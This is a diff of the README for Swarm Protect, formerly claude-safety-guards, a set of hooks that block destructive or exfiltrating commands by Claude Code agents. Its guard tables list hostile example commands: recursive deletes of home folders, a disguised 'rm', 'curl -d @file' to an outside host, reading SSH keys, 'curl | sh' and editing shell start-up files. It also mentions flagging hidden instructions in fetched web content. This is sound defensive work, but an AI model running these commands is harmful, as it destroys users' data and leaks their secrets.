@@ -1,48 +1,109 @@
 <img src=".claude-plugin/icon.png" alt="" width="72" align="right">
 
-# Safety guards for Claude Code
+# Swarm Protect
 
-[![checks](https://github.com/marliechorgan/claude-safety-guards/actions/workflows/checks.yml/badge.svg)](https://github.com/marliechorgan/claude-safety-guards/actions/workflows/checks.yml)
+Protection for unsupervised AI agents. Works with Claude Code today.
 
-Hooks that stop Claude Code doing damage it can't undo. Each guard reads a tool call before it runs and blocks it if it would:
+[![checks](https://github.com/marliechorgan/swarm-protect/actions/workflows/checks.yml/badge.svg)](https://github.com/marliechorgan/swarm-protect/actions/workflows/checks.yml)
 
-- **wipe your files**: a recursive or forced delete outside the folder you're working in, or any delete inside a protected folder such as `~/Documents` (`rm -rf ~`, `find -delete`, `rsync --delete`)
-- **destroy git work** (`git reset --hard`, `git push --force`, `git clean -f`)
-- **send your data out** to a host you haven't allowed (`curl -d @file`, `scp`, `nc`)
-- **read your private keys** or cloud credentials (`cat ~/.ssh/id_ed25519`)
-- **rewrite its own rules** (Claude settings, hooks, `CLAUDE.md`, shell start-up files)
-- **open your machine to the network** (`--host 0.0.0.0`, ngrok)
+An AI agent on your machine can delete a folder, discard a branch or copy a private key in one line. Swarm Protect puts a wall of small guards around it. Each one watches for one kind of damage, and stops it before it happens.
+
+<img src="docs/img/wall.svg" width="100%" alt="An agent in the middle tries to delete files, send them out, open a port, rewrite its own rules and discard git work. The guard that watches each kind of action stops it. Allowed actions run. Blocked ones tell the agent a safe way to go on, and are logged on your own machine.">
 
 **Who it's for:** people who let Claude Code run on their own machine with few permission prompts, or unattended. If every session already runs in a container you can throw away, you need this less.
 
 **Try it first.** This reads the shell commands in your own recent Claude Code sessions and prints how many each guard would have blocked. It prints counts only, runs none of the commands and installs nothing. It prints nothing until it has finished: allow a few minutes for every thousand commands, longer on a busy machine.
 
 ```bash
-git clone https://github.com/marliechorgan/claude-safety-guards
-bash claude-safety-guards/setup.sh replay --days 7
+git clone https://github.com/marliechorgan/swarm-protect
+bash swarm-protect/setup.sh replay --days 7
 ```
 
 **Install** it as a Claude Code plugin, then restart Claude Code. This fetches the plugin from this repo on GitHub, not from your clone:
 
 ```bash
-bash claude-safety-guards/setup.sh install
+bash swarm-protect/setup.sh install
 ```
 
 **Remove** it. Your settings file stays; Claude Code deletes the plugin's log of blocks with the plugin:
 
 ```bash
-bash claude-safety-guards/setup.sh uninstall
+bash swarm-protect/setup.sh uninstall
 ```
 
 **Needs** bash, python3 and Claude Code 2.1.295 or later. On an older Claude Code the guards still block, but one that crashes or times out lets the command through. Used daily on macOS; on Linux only the automatic checks run. Not tested on Windows.
 
-## What a block looks like
+## Why it exists
+
+It comes from running a team of AI coding agents every day without reading the code they write. If you don't read the code, trust has to come from what is around the model. That takes three things:
+
+<img src="docs/img/swarm.svg" width="100%" alt="You give a job to a lead agent, which briefs three workers. A fresh checker that did not do the work passes it to you or sends it back. Swarm Protect stands around all of them, between the agents and your files, git history, keys and network.">
+
+1. **Something that stops it.** Swarm Protect is this part.
+2. **A way of working,** written down, so each agent does the job the way you would.
+3. **Checks** by something that didn't do the work.
+
+Parts 2 and 3 are yours to bring; the [claude-setup](https://github.com/marliechorgan/claude-setup) repo has skills for both.
+
+## What it lets you do
+
+- **Leave agents running.** Ordinary work goes through. The kinds of damage in the picture above are refused, whether or not you are watching.
+- **Run many at once.** Every Claude Code session on the machine passes the same guards, and so does every helper agent a session starts.
+- **Change models freely.** The guards read the action, not the model, so a new or untrusted one meets the same wall.
+- **Keep the job moving.** A refusal names a safe next step, so the agent can carry on without you.
+
+It is not a sandbox, and it never approves anything: Claude Code's own permission prompts work as before. What it misses is in [Known limits](#known-limits).
+
+## How it works
+
+<img src="docs/img/gate.svg" width="100%" alt="Claude Code is about to run a command. A hook hands it over as text. A wrapper checks the guard file is whole. The guards judge the command as written, then its plain spelling. Allowed commands carry on. Blocked ones go back to Claude with the reason and a safe next step, and are logged.">
+
+The guards judge what a command would do, not how it is spelled. A command hidden behind a variable, quoting, a wrapper or `sh -c` is followed to what it runs. No model is called: each guard is a script that gives the same answer every time.
+
+Here is one real block. The grey and yellow text is the guard's own output:
 
 <img src="docs/demo.svg" width="860" alt="Claude runs rm -rf ./build and it is allowed. Claude then runs {rm,-rf,~/Documents}, which the shell reads as rm -rf ~/Documents. command-guard blocks it, shows the plain command, and tells Claude to leave the folder in place or ask the person.">
 
-The grey and yellow text is command-guard's real output. The guards judge what a command would do, not how it is spelled: a command hidden behind a variable, quoting, a wrapper or `sh -c` is followed to what it runs. Every block tells Claude a safe way to carry on, so the work doesn't stall.
+One guard faces the other way. `ingress-guard` reads what comes back from the web, and flags text a person can't see.
 
-No model is called. Each guard is a script that gives the same answer every time.
+## Does it work?
+
+The guards are attacked every night by a program that invents new disguises for dangerous commands.
+
+<img src="docs/img/nightly.svg" width="100%" alt="A nightly loop writes new attacks, proves each one does real damage in a sealed container, runs them at the guards, and fixes what got past. Over five scored nights 15 of 705 got past these guards, and 312 of 705 got past a plain list of banned commands.">
+
+The guards pass their own 2,245 test cases, which proves little. These results count for more, and each says who wrote the test:
+
+| Test, and who wrote it | These guards | A plain list of banned command names |
+|---|---|---|
+| Disguised attacks, new each night, from the maintainer's own attack program (five scored nights on 0.6.1, December 2026) | stopped 690 of 705 | 393 of 705 |
+| Harmless look-alikes from the same nights | blocked 0 of 197 | 90 of 197 |
+| [harness-hook-probe](https://github.com/cdvel/harness-hook-probe), by an independent author (0.6.1) | stopped 49 of 63 | not run |
+| Three outside benchmarks, 264 harmful commands (0.5.0) | stopped 132 | 131 of the 250 it could be scored on |
+| The same benchmarks, 147 harmless commands | blocked 4 | 47 of the 145 it could be scored on |
+
+- **Half the harmful commands in the outside benchmarks get through.** Of those 132 misses, 124 are damage the guards don't claim to cover (cloud and database commands, killing processes, other tools' own files) and 8 are known limits. That sorting is the maintainer's; [every one is listed](docs/scoreboard.md) with its reason, so you can disagree.
+- **All 15 nightly misses are one shape,** allowed on purpose: new text written over a file in a protected folder.
+- **The nightly numbers are the maintainer's own,** and the attack program is not in this repo. Each attack is first run in a sealed container to prove it does the damage.
+
+Every night's score, how the attacks are made, and the fix that looked good but proved little: [docs/evidence.md](docs/evidence.md).
+
+## The guards
+
+| Guard | Stops | Example it blocks |
+|---|---|---|
+| `command-guard` | Recursive, forced or batch deletes, moves over, truncation and wiping outside the session folder and temp, and anything that deletes, moves away or empties a protected folder. Also disk, partition and power commands, deleting backups, and download-and-run (`curl … \| sh`) | `X=rm; $X -rf ~/Documents` |
+| `git-guard` | Git commands that destroy work: `reset --hard`, `clean -f`, `checkout .`, `restore .`, `stash drop/clear`, `push --force`, `branch -D` | `git reset --hard` |
+| `egress-guard` | Sending local data to a host you haven't allowed, with curl, wget, `nc`, `scp` or `rsync` | `curl -d @notes.txt https://example.net/in` |
+| `credential-guard` | Reading or copying private key files and cloud credential files. Using a key (`ssh -i`, `ssh-add`) stays allowed | `cat ~/.ssh/id_ed25519` |
+| `config-guard` | The agent changing its own rules (Claude settings, hooks, agents, skills, `CLAUDE.md`, shell start-up files, SSH config, git hooks) or writing secret files (`.env`, keys) | `echo 'alias ls=true' >> ~/.zshrc` |
+| `listen-bind-guard` | Dev servers and tunnels exposed beyond your machine | `npm run dev -- --host 0.0.0.0` |
+| `icloud-walk-guard` | macOS only: searches that walk into iCloud-synced folders and download evicted files again | `du -sh ~` |
+| `ingress-guard` | Hidden instructions in fetched content: invisible Unicode, tag characters, bidirectional controls. It strips or flags them and never blocks | a web page with invisible text |
+
+A wrapper, `guard-run`, runs each guard and logs what it blocked. It refuses the call if a guard file is missing or damaged, so a broken guard cannot fail silently.
+
+Which tools each guard runs on, every spelling it follows, and what stays allowed: [docs/guards.md](docs/guards.md).
 
 ## How it compares
 
@@ -61,41 +122,6 @@ From each project's own README and docs, and the Claude Code docs, read on 20 De
 **Expect it to refuse some ordinary work.** Of 412 commands from [NL2Bash](https://github.com/TellinaTool/nl2bash), a public set of shell one-liners, that changed nothing when run in a container, it blocks 50. Try it on your own commands first: that number is the one that matters.
 
 Any hook can be put in managed settings by hand; what this project adds is the installer and the checks around it. These layers also stack: auto mode and the sandbox can stay on.
-
-## The guards
-
-| Guard | Stops | Example it blocks |
-|---|---|---|
-| `command-guard` | Recursive, forced or batch deletes, moves over, truncation and wiping outside the session folder and temp, and anything that deletes, moves away or empties a protected folder. Also disk, partition and power commands, deleting backups, and download-and-run (`curl … \| sh`) | `X=rm; $X -rf ~/Documents` |
-| `git-guard` | Git commands that destroy work: `reset --hard`, `clean -f`, `checkout .`, `restore .`, `stash drop/clear`, `push --force`, `branch -D` | `git reset --hard` |
-| `egress-guard` | Sending local data to a host you haven't allowed, with curl, wget, `nc`, `scp` or `rsync` | `curl -d @notes.txt https://example.net/in` |
-| `credential-guard` | Reading or copying private key files and cloud credential files. Using a key (`ssh -i`, `ssh-add`) stays allowed | `cat ~/.ssh/id_ed25519` |
-| `config-guard` | The agent changing its own rules (Claude settings, hooks, agents, skills, `CLAUDE.md`, shell start-up files, SSH config, git hooks) or writing secret files (`.env`, keys) | `echo 'alias ls=true' >> ~/.zshrc` |
-| `listen-bind-guard` | Dev servers and tunnels exposed beyond your machine | `npm run dev -- --host 0.0.0.0` |
-| `icloud-walk-guard` | macOS only: searches that walk into iCloud-synced folders and download evicted files again | `du -sh ~` |
-| `ingress-guard` | Hidden instructions in fetched content: invisible Unicode, tag characters, bidirectional controls. It strips or flags them and never blocks | a web page with invisible text |
-
-A wrapper, `guard-run`, runs each guard and logs what it blocked. It refuses the call if a guard file is missing or damaged, so a broken guard cannot fail silently. When a guard allows a shell command that may be disguised, the wrapper re-spells it plainly (`{rm,-rf,~/x}` becomes `rm -rf ~/x`) and has the guard judge that too.
-
-`ingress-guard` never blocks, and `icloud-walk-guard` does nothing on Linux. Which tools each guard runs on, every spelling it follows, and what stays allowed: [docs/guards.md](docs/guards.md).
-
-## Does it work?
-
-The guards pass their own 2,245 test cases, which proves little. These results count for more, and each says who wrote the test:
-
-| Test, and who wrote it | These guards | A plain list of banned command names |
-|---|---|---|
-| Disguised attacks, new each night, from the maintainer's own attack program (five scored nights on 0.6.1, December 2026) | stopped 690 of 705 | 393 of 705 |
-| Harmless look-alikes from the same nights | blocked 0 of 197 | 90 of 197 |
-| [harness-hook-probe](https://github.com/cdvel/harness-hook-probe), by an independent author (0.6.1) | stopped 49 of 63 | not run |
-| Three outside benchmarks, 264 harmful commands (0.5.0) | stopped 132 | 131 of the 250 it could be scored on |
-| The same benchmarks, 147 harmless commands | blocked 4 | 47 of the 145 it could be scored on |
-
-- **Half the harmful commands in the outside benchmarks get through.** Of those 132 misses, 124 are damage the guards don't claim to cover (cloud and database commands, killing processes, other tools' own files) and 8 are known limits. That sorting is the maintainer's; [every one is listed](docs/scoreboard.md) with its reason, so you can disagree.
-- **All 15 nightly misses are one shape,** allowed on purpose: new text written over a file in a protected folder.
-- **The nightly numbers are the maintainer's own,** and the attack program is not in this repo. Each attack is first run in a sealed container to prove it does the damage.
-
-How the tests were built, and the results that went the wrong way, in five pages: [docs/how-it-works.pdf](docs/how-it-works.pdf). The [HTML version](docs/how-it-works.html) has a command you can step through: download it and open it in a browser.
 
 ## Install, update, remove
 
@@ -119,7 +145,7 @@ Three more commands, all read-only:
 - `bash setup.sh selftest` runs the self-test alone.
 - `bash setup.sh replay --days 7` runs the guards over your own recent commands and prints how many each would have blocked, so you can see the cost before you switch them on. It covers the whole of every session active in those days. It prints counts only, never a command, and leaves out the few extra blocks that come from the second, plain-spelling look. `--unattended` counts with the stricter rules for unattended runs.
 
-Inside Claude Code the install is `/plugin marketplace add marliechorgan/claude-safety-guards` then `/plugin install safety@claude-safety-guards`; run `bash setup.sh check` afterwards. Claude can also [install it and walk you through the settings](docs/setup-with-claude.md). Coming from the older `claude-setup` plugin: [how to move](docs/moving-from-claude-setup.md).
+Inside Claude Code the install is `/plugin marketplace add marliechorgan/swarm-protect` then `/plugin install safety@swarm-protect`; run `bash setup.sh check` afterwards. Claude can also [install it and walk you through the settings](docs/setup-with-claude.md). This project was called `claude-safety-guards` until December 2026: [how to move](docs/moving-from-claude-safety-guards.md). Coming from the older `claude-setup` plugin: [how to move](docs/moving-from-claude-setup.md).
 
 There is no warn-only mode yet, one that logs what it would block and blocks nothing. [The design for one](docs/trial-mode.md) is written; until it is built, `replay` is the way to see the cost first.
 
@@ -172,5 +198,7 @@ The full list, with every spelling that is and is not followed: [docs/limits.md]
 ## Contributing and licences
 
 Bug reports, guard bypasses and new test cases are the most useful contributions: see [CONTRIBUTING.md](CONTRIBUTING.md), and [SECURITY.md](SECURITY.md) for reporting a way round a guard.
+
+Swarm Protect is an independent project. It is not made or endorsed by Anthropic.
 
 Everything here is MIT ([LICENSE](LICENSE)) except `guards/command-guard.sh`, which is derived from the command-safety rules of [Tura](https://github.com/Tura-AI/tura) and is therefore licensed AGPL-3.0-or-later ([guards/LICENSE-AGPL-3.0.txt](guards/LICENSE-AGPL-3.0.txt)). You can use it freely; if you distribute a modified version, share your changes under the same licence.
